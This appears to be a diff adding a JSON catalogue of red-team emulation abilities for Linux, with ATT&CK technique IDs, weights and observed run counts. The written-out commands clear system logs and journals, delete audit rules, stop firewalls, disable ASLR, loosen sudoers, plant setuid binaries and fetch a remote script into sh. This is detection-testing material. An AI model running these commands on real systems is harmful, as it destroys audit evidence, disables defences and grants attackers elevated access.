+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "0d971ee4c16e3bdc29fff319b3a1cd27",
+   "name": "chmod - Change file or folder mode (symbolic mode) recursively",
+   "technique_id": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac Permissions",
+   "command": "chmod -R a+w /tmp/AtomicRedTeam/atomics/T1222.002",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "8a60db80ab6f4a6b1db758c95bacfafa",
+   "name": "Edit UFW firewall ufw.conf file",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "echo \"# THIS IS A COMMENT\" >> /etc/ufw/ufw.conf; grep \"# THIS IS A COMMENT\" /etc/ufw/ufw.conf",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "f97de07a3b9e3b132f7bc42680151d81",
+   "name": "Edit UFW firewall main configuration file",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "echo \"# THIS IS A COMMENT\" >> /etc/default/ufw; grep \"# THIS IS A COMMENT\" /etc/default/ufw",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "4d4b29abb6b1e580e33c0035c1fc37ad",
+   "name": "rm -rf",
+   "technique_id": "T1685.006",
+   "technique_name": "Disable or Modify Tools: Clear Linux or Mac System Logs",
+   "command": "sudo rm -rf /var/log/system.log; if [ -d /var/audit ] ; then sudo rm -rf /var/audit/20220725213300.202208110700021 ; fi",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "0e7a0f10963e6e6e5071b2fbf42fbf02",
+   "name": "Disable ASLR Via sysctl parameters - Linux",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "sysctl -w kernel.randomize_va_space=0",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "c9d392b7f499b974aef4e93c8d96a88c",
+   "name": "Delete all auditd rules using auditctl",
+   "technique_id": "T1685.004",
+   "technique_name": "Disable or Modify Tools: Disable or Modify Linux Audit System Log",
+   "command": "auditctl -D",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "57c937f19b6539e983cb807ad74e9cd8",
+   "name": "Tail the UFW firewall log file",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "tail /var/log/ufw.log",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "69ac4d0ed190b9442fca7e16f649a2be",
+   "name": "Suspend History",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "set +o history",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "43f15cc3341140cd5a9d635d456593f5",
+   "name": "chmod - Change file or folder mode (symbolic mode)",
+   "technique_id": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac Permissions",
+   "command": "chmod a+w /tmp/AtomicRedTeam/atomics/T1222.002",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "0503af9fd6d1fbc9ddc632c91e32d2de",
+   "name": "Chown through c script",
+   "technique_id": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac Permissions",
+   "command": "sudo /tmp/T1222002own 2a24e8_chown.c",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "da03142f3c859db6a08d57accc7d2aa8",
+   "name": "Stop/Start UFW firewall systemctl",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "systemctl stop ufw",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "2637ff89f9e72d9eb894cf5ab38ac208",
+   "name": "Modify/delete iptables firewall rules",
+   "technique_id": "T1686",
+   "technique_name": "Disable or Modify System Firewall",
+   "command": "iptables -D OUTPUT -p tcp --dport 21 -j DROP",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "0aaebed766f7120873d5ad90c23355f8",
+   "name": "Overwrite Linux Mail Spool",
+   "technique_id": "T1685.006",
+   "technique_name": "Disable or Modify Tools: Clear Linux or Mac System Logs",
+   "command": "echo 0> /var/spool/mail/root",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "0b374c7b15574966972019d04b5e4b8b",
+   "name": "AWS - Remove VPC Flow Logs using Stratus",
+   "technique_id": "T1685.002",
+   "technique_name": "Disable or Modify Tools: Disable or Modify Cloud Log",
+   "command": "export AWS_REGION=us-west-2 ; cd $PathToAtomicsFolder/T1685.002/src; echo \"starting warmup\"; ./stratus warmup aws.defense-evasion.vpc-remove-flow-logs; echo \"starting detonate\"; ./stratus detonate aws.defense-evasion.vpc-remove-flow-logs --force",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "4b0de71ecc4051c47797ca02ae3204bc",
+   "name": "Setting the HISTSIZE environment variable",
+   "technique_id": "T1690",
+   "technique_name": "Prevent Command History Logging",
+   "command": "echo $HISTSIZE; export HISTSIZE=0; echo \"runnning some commands to populate the history\"; whoami; groups; if [ $(echo $HISTSIZE) -eq 0 ]; then echo \"\\$HISTSIZE is zero\"; else HIST_LENGTH=$(wc -l $HISTFILE); echo \"\\$HISTSIZE is not zero, history size is $HIST_LENGTH\";  fi",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "02a5491f1c325b55303f34abb458b811",
+   "name": "Reboot Linux Host via Kernel System Request",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "echo 1> /proc/sys/kernel/sysrq ; echo b> /proc/sysrq-trigger",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "fe3840e48a28eda88466867b6bb7dbea",
+   "name": "Auditing Configuration Changes on Linux Host",
+   "technique_id": "T1685",
+   "technique_name": "Disable or Modify Tools",
+   "command": "sed -i '$ a #art_test_1562_006_1' /etc/audisp/audispd.conf; if [ -f \"/etc/auditd.conf\" ];; then sed -i '$ a #art_test_1562_006_1' /etc/auditd.conf; else sed -i '$ a #art_test_1562_006_1' /etc/audit/auditd.conf; fi ; sed -i '$ a #art_test_1562_006_1' /etc/libaudit.conf",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "4a2dd0eceebc5e00fbcefce0f03bf004",
+   "name": "Delete system journal logs via rm and journalctl utilities",
+   "technique_id": "T1685.006",
+   "technique_name": "Disable or Modify Tools: Clear Linux or Mac System Logs",
+   "command": "sudo rm /var/log/journal/* #physically deletes the journal files, and not just their content; sudo journalctl --vacuum-time=0 #clears the journal while still keeping the journal files in place",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "51afda0aa9b69dc58a796c9569fd84c7",
+   "name": "Overwrite Linux Log",
+   "technique_id": "T1685.006",
+   "technique_name": "Disable or Modify Tools: Clear Linux or Mac System Logs",
+   "command": "echo 0> /var/log/secure",
+   "tactics": [
+    "defense-impairment"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "dca411f2ebdac351c96959066ac30a68",
+   "name": "Add or copy content to clipboard with xClip",
+   "technique_id": "T1115",
+   "technique_name": "Clipboard Data",
+   "command": "apt install xclip -y; history | tail -n 30 | xclip -sel clip; xclip -o > history.txt",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 7,
+    "ran_invisible": 7
+   }
+  },
+  {
+   "ability_id": "2c79f238a874947ce287bd7f83e0fb9b",
+   "name": "Encrypts collected data with AES-256 and Base64",
+   "technique_id": "T1560.001",
+   "technique_name": "Archive Collected Data: Archive via Utility",
+   "command": "zip -r  /tmp/t1560/t1560_data.zip /tmp/t1560; openssl enc -aes-256-cbc -pass pass:atomic_enc_pass -p -in /tmp/t1560/t1560_data.zip -out /tmp/t1560/t1560_data.enc ; cat /tmp/t1560/t1560_data.enc | base64",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "1c327e5975504fa79547447421c5b670",
+   "name": "Data Encrypted with zip and gpg symmetric",
+   "technique_id": "T1560.001",
+   "technique_name": "Archive Collected Data: Archive via Utility",
+   "command": "mkdir -p /tmp/T1560; cd /tmp/T1560; touch a b c d e f g; zip --password \"InsertPasswordHere\" /tmp/T1560/T1560 ./*; echo \"InsertPasswordHere\" | gpg --batch --yes --passphrase-fd 0 --output /tmp/T1560/T1560.zip.gpg -c /tmp/T1560/T1560.zip; ls -l /tmp/T1560",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 5,
+    "failed": 0,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "5fab72013505efcd896475f9fe06c280",
+   "name": "Capture Linux Desktop using Import Tool",
+   "technique_id": "T1113",
+   "technique_name": "Screen Capture",
+   "command": "import -window root /tmp/T1113_desktop.png",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "099395411c4b883e0addb4f66dec9544",
+   "name": "Data Compressed - nix - zip",
+   "technique_id": "T1560.001",
+   "technique_name": "Archive Collected Data: Archive via Utility",
+   "command": "zip $HOME/data.zip /var/log/{w,b}tmp",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "4db9778077d77bc4d55d05023ffc36cd",
+   "name": "Find and dump sqlite databases (Linux)",
+   "technique_id": "T1005",
+   "technique_name": "Data from Local System",
+   "command": "cd $HOME; curl -O https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1005/src/art; curl -O https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1005/src/gta.db; curl -O https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1005/src/sqlite_dump.sh; chmod +x sqlite_dump.sh; find . ! -executable -exec bash -c 'if [[ \"$(head -c 15 {} | strings)\" == \"SQLite format 3\" ]]; then echo \"{}\"; ./sqlite_dump.sh {}; fi' \\;",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 6,
+    "failed": 1,
+    "ran_invisible": 7
+   }
+  },
+  {
+   "ability_id": "18b624a0c60972f73fc04ac083883079",
+   "name": "Stage data from Discovery.sh",
+   "technique_id": "T1074.001",
+   "technique_name": "Data Staged: Local Data Staging",
+   "command": "curl -s https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1074.001/src/Discovery.sh | sh -s > /tmp/T1074.001_discovery.log",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 16,
+    "failed": 0,
+    "ran_invisible": 15
+   }
+  },
+  {
+   "ability_id": "3f92476875c5ba5acad424dbf15bce4d",
+   "name": "Data Compressed - nix - gzip Single File",
+   "technique_id": "T1560.001",
+   "technique_name": "Archive Collected Data: Archive via Utility",
+   "command": "test -e $HOME/victim-gzip.txt && gzip -k $HOME/victim-gzip.txt || (echo 'confidential! SSN: 078-05-1120 - CCN: 4000 1234 5678 9101' >> $HOME/victim-gzip.txt; gzip -k $HOME/victim-gzip.txt)",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 5,
+    "failed": 0,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "b87adfc0c92e77845da477f44a4d1944",
+   "name": "Data Compressed - nix - tar Folder or File",
+   "technique_id": "T1560.001",
+   "technique_name": "Archive Collected Data: Archive via Utility",
+   "command": "tar -cvzf $HOME/data.tar.gz $HOME/$USERNAME",
+   "tactics": [
+    "collection"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 3,
+    "ran_invisible": 7
+   }
+  },
+  {
+   "ability_id": "3e78d2e02cf72b0ed83ba4849ff1f32e",
+   "name": "Do reconnaissance for files that have the setgid bit set",
+   "technique_id": "T1548.001",
+   "technique_name": "Abuse Elevation Control Mechanism: Setuid and Setgid",
+   "command": "find /usr/bin -perm -2000",
+   "tactics": [
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 3,
+    "failed": 0,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "01e21d6da2e0183cf00dd5036ee4ba28",
+   "name": "Set a SetUID flag on file",
+   "technique_id": "T1548.001",
+   "technique_name": "Abuse Elevation Control Mechanism: Setuid and Setgid",
+   "command": "sudo touch /tmp/evilBinary; sudo chown root /tmp/evilBinary; sudo chmod u+xs /tmp/evilBinary",
+   "tactics": [
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 8,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "3e1dbbddf490e1869a130a07cb254e5f",
+   "name": "Do reconnaissance for files that have the setuid bit set",
+   "technique_id": "T1548.001",
+   "technique_name": "Abuse Elevation Control Mechanism: Setuid and Setgid",
+   "command": "find /usr/bin -perm -4000",
+   "tactics": [
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "a154953a1f2c0f570e42e7ee73788df8",
+   "name": "Disable tty_tickets for sudo caching",
+   "technique_id": "T1548.003",
+   "technique_name": "Abuse Elevation Control Mechanism: Sudo and Sudo Caching",
+   "command": "sudo sh -c \"echo Defaults \"'!'\"tty_tickets >> /etc/sudoers\"; sudo visudo -c -f /etc/sudoers",
+   "tactics": [
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "0e43a2cb76678e7dcaeb96646fa99c14",
+   "name": "Provide the SetUID capability to a file",
+   "technique_id": "T1548.001",
+   "technique_name": "Abuse Elevation Control Mechanism: Setuid and Setgid",
+   "command": "touch /tmp/evilBinary; sudo setcap cap_setuid=ep /tmp/evilBinary",
+   "tactics": [
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "b75167c93041f3e37b246961277b128a",
+   "name": "Set a SetGID flag on file",
+   "technique_id": "T1548.001",
+   "technique_name": "Abuse Elevation Control Mechanism: Setuid and Setgid",
+   "command": "sudo touch /tmp/evilBinary; sudo chown root /tmp/evilBinary; sudo chmod g+xs /tmp/evilBinary",
+   "tactics": [
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "f1debf348737a5744911d71cec0ca4ea",
+   "name": "Unlimited sudo cache timeout",
+   "technique_id": "T1548.003",
+   "technique_name": "Abuse Elevation Control Mechanism: Sudo and Sudo Caching",
+   "command": "sudo sed -i 's/env_reset.*$/env_reset,timestamp_timeout=-1/' /etc/sudoers; sudo visudo -c -f /etc/sudoers",
+   "tactics": [
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "f489321f31b6ef36304294562d3d4645",
+   "name": "Remote System Discovery - ip neighbour",
+   "technique_id": "T1018",
+   "technique_name": "Remote System Discovery",
+   "command": "ip neighbour show",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "78fc18855f16752f95067bc882557ef4",
+   "name": "View sudoers access",
+   "technique_id": "T1087.001",
+   "technique_name": "Account Discovery: Local Account",
+   "command": "if [ -f /etc/sudoers ]; then sudo cat /etc/sudoers > /tmp/T1087.001.txt; fi;; if [ -f /usr/local/etc/sudoers ]; then sudo cat /usr/local/etc/sudoers > /tmp/T1087.001.txt; fi;; cat /tmp/T1087.001.txt",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "74f5140a14273acffca8154b94ce2b54",
+   "name": "Enumerate Kernel Driver Files (Linux)",
+   "technique_id": "T1652",
+   "technique_name": "Device Driver Discovery",
+   "command": "find /lib/modules/$(uname -r)/kernel/drivers -name \"*.ko*\"",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "d7456d8122cfc76421fc4806934fc448",
+   "name": "Linux List Kernel Modules",
+   "technique_id": "T1082",
+   "technique_name": "System Information Discovery",
+   "command": "lsmod; kmod list; grep vmw /proc/modules",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "40e77f5ee2d3d426ec1a7eb624df6f2f",
+   "name": "Discover System Language by locale file",
+   "technique_id": "T1614.001",
+   "technique_name": "System Location Discovery: System Language Discovery",
+   "command": "[ -f /etc/locale.conf ] && cat /etc/locale.conf || cat /etc/default/locale",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "d29305a9be37f6892e33f7ee7c06b880",
+   "name": "Remote System Discovery - ip tcp_metrics",
+   "technique_id": "T1018",
+   "technique_name": "Remote System Discovery",
+   "command": "ip tcp_metrics show |grep --invert-match \"^127\\.\"",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "7c7e4225ee879f65e7970d211b5ba7b7",
+   "name": "AWS - EC2 Enumeration from Cloud Instance",
+   "technique_id": "T1580",
+   "technique_name": "Cloud Infrastructure Discovery",
+   "command": "export AWS_REGION=us-west-2; cd $PathToAtomicsFolder/T1580/src; echo \"Stratus: Start Warmup.\"; ./stratus warmup aws.discovery.ec2-enumerate-from-instance; echo \"Stratus: Start Detonate.\"; ./stratus detonate aws.discovery.ec2-enumerate-from-instance",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "c6d457b89710a7223c62091943b0bcc1",
+   "name": "Port Scan Nmap",
+   "technique_id": "T1046",
+   "technique_name": "Network Service Discovery",
+   "command": "sudo nmap -sS 192.168.1.0/24 -p 80; telnet 192.168.1.1 80; nc -nv 192.168.1.1 80",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "56d3e96f71813c85464d7edcde7dca5d",
+   "name": "Remote System Discovery - netstat",
+   "technique_id": "T1018",
+   "technique_name": "Remote System Discovery",
+   "command": "netstat -r | grep default",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "61b75b3c87d87f8f1983ebf9c6e3f960",
+   "name": "Security Software Discovery - ps (Linux)",
+   "technique_id": "T1518.001",
+   "technique_name": "Software Discovery: Security Software Discovery",
+   "command": "ps aux | egrep 'falcond|nessusd|cbagentd|td-agent|packetbeat|filebeat|auditbeat|osqueryd'",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "a990072f8516ebc9cfe2608e65f21433",
+   "name": "System Service Discovery - systemctl/service",
+   "technique_id": "T1007",
+   "technique_name": "System Service Discovery",
+   "command": "if [ \"$(uname)\" = 'FreeBSD' ]; then service -e; else systemctl --type=service; fi;",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "d428d9cc759318526a1529dfda1417f4",
+   "name": "Nix File and Directory Discovery",
+   "technique_id": "T1083",
+   "technique_name": "File and Directory Discovery",
+   "command": "ls -a >> /tmp/T1083.txt; if [ -d /Library/Preferences/ ]; then ls -la /Library/Preferences/ > /tmp/T1083.txt; fi;; file */* *>> /tmp/T1083.txt; cat /tmp/T1083.txt 2>/dev/null; find . -type f; ls -R | grep \":$\" | sed -e 's/:$//' -e 's/[^-][^\\/]*\\//--/g' -e 's/^/ /' -e 's/-/|/'; locate *; which sh",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "f89966e8314b66ce3482ad6b2b2dd027",
+   "name": "Network Share Discovery - linux",
+   "technique_id": "T1135",
+   "technique_name": "Network Share Discovery",
+   "command": "smbstatus --shares",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "de10885aaa24cc74dd16b27befe0c508",
+   "name": "Port Scan using nmap (Port range)",
+   "technique_id": "T1046",
+   "technique_name": "Network Service Discovery",
+   "command": "nmap -Pn -sV -p 0-65535 127.0.0.1",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "1d87f5f8838a166e5035179c33e3d615",
+   "name": "Discover System Language with localectl",
+   "technique_id": "T1614.001",
+   "technique_name": "System Location Discovery: System Language Discovery",
+   "command": "localectl status",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "fc5dd23fbe8b66fdfc6501a601ba9b86",
+   "name": "Examine password complexity policy - CentOS/RHEL 6.x",
+   "technique_id": "T1201",
+   "technique_name": "Password Policy Discovery",
+   "command": "cat /etc/pam.d/system-auth; cat /etc/security/pwquality.conf",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "d5e92194b9b9de676caf2164b72c3435",
+   "name": "View accounts with UID 0",
+   "technique_id": "T1087.001",
+   "technique_name": "Account Discovery: Local Account",
+   "command": "grep 'x:0:' /etc/passwd > /tmp/T1087.001.txt; grep '*:0:' /etc/passwd >> /tmp/T1087.001.txt; cat /tmp/T1087.001.txt 2>/dev/null",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "1cac00896661be81f2dd242c94bb84be",
+   "name": "Remote System Discovery - sweep",
+   "technique_id": "T1018",
+   "technique_name": "Remote System Discovery",
+   "command": "for ip in $(seq 1 254); do ping -c 1 192.168.1.$ip; [ $? -eq 0 ] && echo \"192.168.1.$ip UP\" || : ; done",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "1009be39ac787d804ca18c9c2ff3943a",
+   "name": "Device Driver Discovery (Linux)",
+   "technique_id": "T1652",
+   "technique_name": "Device Driver Discovery",
+   "command": "lsmod",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "e037b87a48373a76106c0e4a164bcdf7",
+   "name": "System Network Configuration Discovery",
+   "technique_id": "T1016",
+   "technique_name": "System Network Configuration Discovery",
+   "command": "if [ \"$(uname)\" = 'FreeBSD' ]; then cmd=\"netstat -Sp tcp\"; else cmd=\"netstat -ant\"; fi;; if [ -x \"$(command -v arp)\" ]; then arp -a; else echo \"arp is missing from the machine. skipping...\"; fi;; if [ -x \"$(command -v ifconfig)\" ]; then ifconfig; else echo \"ifconfig is missing from the machine. skipping...\"; fi;; if [ -x \"$(command -v ip)\" ]; then ip addr; else echo \"ip is missing from the machine. skipping...\"; fi;; if [ -x \"$(command -v netstat)\" ]; then $cmd | awk '{print $NF}' | grep -v '[[:lower:]]' | sort | uniq -c; else echo \"netstat is missing from the machine. skipping...\"; fi;",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "26d3702887944abcc64b406baf8f8e43",
+   "name": "Enumerate users and groups",
+   "technique_id": "T1087.001",
+   "technique_name": "Account Discovery: Local Account",
+   "command": "groups; id",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "ade7be51b815cbf8908ec931256374b6",
+   "name": "Remote System Discovery - arp nix",
+   "technique_id": "T1018",
+   "technique_name": "Remote System Discovery",
+   "command": "arp -a | grep -v '^?'",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "b1ddc060c050bb98d81abf4070818a10",
+   "name": "Examine password expiration policy - All Linux",
+   "technique_id": "T1201",
+   "technique_name": "Password Policy Discovery",
+   "command": "cat /etc/login.defs",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "5f03605af1c5d84456f2597e177d8206",
+   "name": "Process Discovery - ps",
+   "technique_id": "T1057",
+   "technique_name": "Process Discovery",
+   "command": "ps >> /tmp/loot.txt; ps aux >> /tmp/loot.txt",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "c7774e8f91d08af92b5963742e3ba7f1",
+   "name": "List OS Information",
+   "technique_id": "T1082",
+   "technique_name": "System Information Discovery",
+   "command": "uname -a >> \"/tmp/T1082.txt\"; if [ -f /etc/lsb-release ]; then cat /etc/lsb-release >> \"/tmp/T1082.txt\"; fi; if [ -f /etc/redhat-release ]; then cat /etc/redhat-release >> \"/tmp/T1082.txt\"; fi; if [ -f /etc/issue ]; then cat /etc/issue >> \"/tmp/T1082.txt\"; fi; if [ -f /etc/os-release ]; then cat /etc/os-release >> \"/tmp/T1082.txt\"; fi; uptime >> \"/tmp/T1082.txt\"; cat \"/tmp/T1082.txt\" 2>/dev/null",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "ebfd4c7cf9546d48220c187b2c8538d4",
+   "name": "Active Directory Domain Search",
+   "technique_id": "T1087.002",
+   "technique_name": "Account Discovery: Domain Account",
+   "command": "ldapsearch -H ldap://example.test:389 -x -D user@example.test -w s3CurePssw0rD! -b \"CN=Users,DC=example,DC=test\" -s sub -a always -z 1000 dn",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "0475abc9998e42d07d67958f96697eec",
+   "name": "Discover System Language with locale",
+   "technique_id": "T1614.001",
+   "technique_name": "System Location Discovery: System Language Discovery",
+   "command": "locale",
+   "tactics": [
